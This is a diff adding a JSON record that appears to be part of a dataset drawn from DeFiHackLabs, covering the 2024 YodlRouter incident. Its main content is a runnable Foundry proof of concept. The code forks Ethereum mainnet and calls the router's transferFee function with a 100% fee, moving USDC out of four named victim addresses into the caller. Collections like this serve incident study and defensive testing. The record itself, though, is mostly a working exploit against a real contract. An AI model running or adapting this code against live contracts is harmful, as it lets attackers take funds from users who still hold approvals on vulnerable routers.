@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240801_yodlrouter",
+  "slug": "yodlrouter_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "YodlRouter",
+  "attack_date": "2024-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0xe3a0bc3483ae5a04db7ef2954315133a6f7d228e#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~5k\n// Attacker : https://etherscan.io/address/0xedee6379fe90bd9b85d8d0b767d4a6deb0dc9dcf\n// Attack Contract : https://etherscan.io/address/0x802cfff8d7cb27879e00496843bb69361ff09ab3\n// Vulnerable Contract : https://etherscan.io/address/0xe3a0bc3483ae5a04db7ef2954315133a6f7d228e\n// Attack Tx : https://etherscan.io/tx/0x54f659773dae6e01f83184d4b6d717c7f1bb71c0aa59e8c8f4a57c25271424b3\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xe3a0bc3483ae5a04db7ef2954315133a6f7d228e#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy :\n// Hacking God :\npragma solidity ^0.8.0;\n\ninterface IR {\n    function transferFee(uint256 amount, uint256 feeBps, address token, address from, address to) external;\n}\n\ncontract NoName is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 20_520_368;\n    address internal YodlRouter = 0xE3A0bc3483AE5a04DB7eF2954315133a6F7D228E;\n    address internal USDC = 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(USDC);\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        uint256 amount;\n        uint256 feeBps = 10_000;\n        address token = USDC;\n        address from;\n        address to = address(this);\n\n        // Victim 0\n        from = 0x5322BFF39339eDa261Bf878Fa7d92791Cc969Bb0;\n        amount = 45_588_747_326;\n        IR(YodlRouter).transferFee(amount, feeBps, token, from, to);\n\n        // Victim 1\n        from = 0xa7b7d4ebF1F5035F3b289139baDa62f981f2916E;\n        amount = 1_219_608_225;\n        IR(YodlRouter).transferFee(amount, feeBps, token, from, to);\n\n        // Victim 2\n        from = 0x2c349022df145C1a2eD895B5577905e6F1Bc7881;\n        amount = 1_000_000_000;\n        IR(YodlRouter).transferFee(amount, feeBps, token, from, to);\n\n        // Victim 3\n        from = 0x96D0F726FD900E199680277aAaD326fbdebc6BF9;\n        amount = 1_000_000;\n        IR(YodlRouter).transferFee(amount, feeBps, token, from, to);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-08/YodlRouter_exp.sol",
+    "is_unlisted": true
+  }
+}
